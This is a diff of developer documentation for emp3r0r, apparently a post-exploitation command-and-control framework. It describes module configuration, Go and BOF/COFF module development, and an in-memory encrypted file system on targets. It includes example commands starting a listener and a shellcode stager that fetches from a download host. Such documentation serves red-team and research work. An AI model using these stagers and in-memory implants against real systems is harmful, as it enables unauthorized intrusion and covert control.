@@ -12,29 +12,29 @@ Single JSON definition drives module execution. Common fields:
   "entry": "path or command", // Entry point (script path, exe name, etc.)
   "args": [
     // Optional generic args
-    { "name": "arg1", "type": "string|int|bool|binary", "default": "" }
+    { "name": "arg1", "type": "string|int|bool|binary", "default": "" },
   ],
 
   "script": {
     // For script modules
     "lang": "bash|powershell|python",
     "source": "inline|url|file",
-    "body": "..."
+    "body": "...",
   },
 
   "binary": {
     // For native binaries
     "source": "url or local path",
     "filename": "optional override name",
-    "workdir": "optional working directory"
+    "workdir": "optional working directory",
   },
 
   "coff": {
     // For COFF/BOF modules (powered by praetorian-inc/goffloader)
     "source": "url or local path to .o",
     "export": "function name", // e.g., "main" or "go"
-    "args": [{ "name": "pid", "WireType": "INT", "Value": 123 }]
-  }
+    "args": [{ "name": "pid", "WireType": "INT", "Value": 123 }],
+  },
 }
 ```
 
@@ -43,6 +43,65 @@ Notes:
 - `type` selects which section is used (`script`, `binary`, or `coff`).
 - `coff.args` map to `ResolvedCoffArg` and support `WireType`: `LPSTR`, `LPWSTR`, `INT`, `DWORD`, `QWORD`, `SIZE_T`, `HANDLE`, `PORT`, `UINT`, `BOOL`, `BINARY`.
 - `source` can be HTTPS or bundled path.
+
+## Runtime Invocation
+
+Modules are exposed in the console as root commands named by the literal module `name` value. Run them directly with flags:
+
+```bash
+<module_name> --flag value --other-flag value
+```
+
+Examples:
+
+```bash
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
+shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080 --LISTENER_TYPE http
+```
+
+Completion works through Cobra/Carapace for module names and module flags. Flags with fixed choices should complete against their allowed values.
+
+## Developing a Go Module
+
+emp3r0r supports two Go-based module patterns.
+
+### Pattern A: Built-in Go module (agent command implemented in Go)
+
+This is the pattern used by built-in modules such as `listener` and `file_server`.
+
+1. Define module metadata/options in `core/internal/def/modules.go`.
+2. Map the module to a C2 command in `core/internal/cc/modules/go_module_registry.go`.
+3. Implement the agent-side Cobra command handler in `core/internal/agent/handler/c2cmd.go` or `core/internal/agent/handler/c2cmd_linux.go`.
+
+Codebase examples:
+
+- Module metadata (`Type: "go"`, `Exec: "built-in"`): `core/internal/def/modules.go`
+- Auto runner mapping (`builtInGoModules`): `core/internal/cc/modules/go_module_registry.go`
+- Agent execution handler (`runListener`, `runFileServer`, etc.): `core/internal/agent/handler/c2cmd_runners.go`
+
+This pattern is ideal when you want first-class, built-in behavior with no custom `config.json` under `core/modules/`.
+
+### Pattern B: Custom module that builds Go artifacts
+
+Custom modules are loaded from `core/modules/<module_name>/config.json` and can use `build` to run arbitrary build commands on C2.
+
+Typical flow:
+
+1. Create `core/modules/<module_name>/config.json`.
+2. Set `build` to your Go build command, for example `go build -o module.bin ./cmd/module`.
+3. Put the produced file name in `agent_config.files`.
+4. Choose runtime type:
+
+- Use `agent_config.type: "elf"` for an in-memory Linux executable payload.
+- Use `agent_config.type: "coff"` only for BOF/COFF object modules.
+
+5. Define arguments in `parameters` and `invocation.argv`.
+
+Relevant loader/runtime code:
+
+- Custom module loader: `core/internal/cc/modules/modcustom.go`
+- Agent module runtime switch (`python`, `bash`, `elf`, `coff`, ...): `core/internal/agent/modules/mod.go`
+- JSON parsing/validation examples (including Go-type fixture): `core/internal/cc/modules/modcustom_test.go`
 
 Minimal COFF example:
 
@@ -80,14 +139,50 @@ The JSON schema remains similar to COFF modules:
 }
 ```
 
+## Developing a BOF Module
+
+BOF modules in this repository are regular module folders with `agent_config.type: "coff"` and a compiled object file (`.o`) listed in `agent_config.files`.
+
+Required steps:
+
+1. Create `core/modules/<module_name>/`.
+2. Add source code and a `Makefile` that produces a `.o` file.
+3. Set `config.json`:
+   - `agent_config.type: "coff"`
+   - `agent_config.files: ["<your_object>.o"]`
+   - `invocation.coff.export` to the exported symbol (commonly `go`)
+   - `invocation.coff.args` to map module params to BOF wire types
+4. Optionally set `build: "make"` so the object is rebuilt from the console before execution.
+
+Codebase examples:
+
+- Linux hello BOF module:
+  - `core/modules/hello_linux/config.json`
+  - `core/modules/hello_linux/hello_linux.c`
+  - `core/modules/hello_linux/Makefile`
+- Linux process handles BOF module:
+  - `core/modules/process_list_handles_linux/config.json`
+  - `core/modules/process_list_handles_linux/process_list_handles_linux.c`
+  - `core/modules/process_list_handles_linux/Makefile`
+- Windows BOF module config/artifact:
+  - `core/modules/process_list_handles/config.json`
+  - `core/modules/process_list_handles/ProcessListHandles.x64.o`
+
+Runtime internals:
+
+- Linux COFF execution path: `core/internal/agent/modules/coff_linux.go`
+- Windows COFF execution path: `core/internal/agent/modules/coff_windows.go`
+
 ## In-Memory Helpers
 
 ### System Information (`sysinfo`)
+
 The `sysinfo` command (or `!sysinfo` for agent-side use) provides a comprehensive overview of the target system, including OS details, hardware info, and networking configuration, all collected with minimal overhead.
 
 ### Memory-Backed File System (`mem://`)
+
 emp3r0r implements a transparent, memory-backed file system for agent operations.
+
 - **Prefix**: Use the `mem://` prefix to target memory storage (e.g., `put local_file mem://remote_name`).
 - **Encryption**: Files are transparently encrypted in memory.
 - **Auto-spill**: If memory consumption exceeds limits, files automatically spill to encrypted disk storage.
-- **PTY Support**: In-memory ELF execution supports full PTY, enabling interactive shells for tools run entirely from memory.
